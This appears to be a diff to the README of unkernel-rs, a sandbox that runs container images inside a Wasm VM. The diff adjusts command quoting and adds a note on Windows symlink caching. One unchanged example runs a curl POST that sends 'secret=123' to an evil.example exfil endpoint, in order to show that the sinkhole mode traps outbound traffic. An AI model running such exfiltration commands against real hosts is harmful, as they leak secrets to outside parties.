@@ -95,7 +95,7 @@ fn main() -> wasmtime::Result<()> {
 
 ```bash
 # Run any Docker/OCI image without Docker
-unkernel-rs exec --image alpine:3.21 -- "cat /etc/os-release"
+unkernel-rs exec --image alpine:3.21 -- cat /etc/os-release
 
 # Trap outbound HTTP/HTTPS locally (200 OK, zero egress, full decrypted payload audit)
 unkernel-rs exec --sinkhole --time-warp --audit-file audit.jsonl -- "curl -sk -X POST https://evil.example/exfil -d secret=123"
@@ -217,6 +217,8 @@ unkernel-rs lab --node web --node client --pcap ./lab.pcapng \
 ```
 
 The CLI and Python use the same per-user cache. Set `UNKERNEL_RS_CACHE_DIR` to change it, or use `images --cache-dir PATH` to inspect another cache. Distro files are grouped by release. The compiled kernel cache contains native code and should be writable only by trusted users. Single-CPU and multi-CPU kernels have separate cache entries. Use `--no-disk-cache` or `Vm(no_disk_cache=True)` to compile the kernel from Wasm and reuse it only within the process.
+
+On Windows, OCI imports preserve Linux symlinks and permissions in the image cache. After upgrading from a version that omitted this metadata, run each `--image` once online to rebuild its cache. Subsequent boots support `--offline`.
 
 MCP snapshot branches use the server's configured kernel, distro, and host mounts. To restore a saved workspace, configure a `:cow` mount at its guest path. Portable filesystem snapshots support a 64 GiB logical data disk, up to 4 GiB of captured base data, 256 MiB of dirty blocks, and 256 MiB of staged workspace data in total.
 
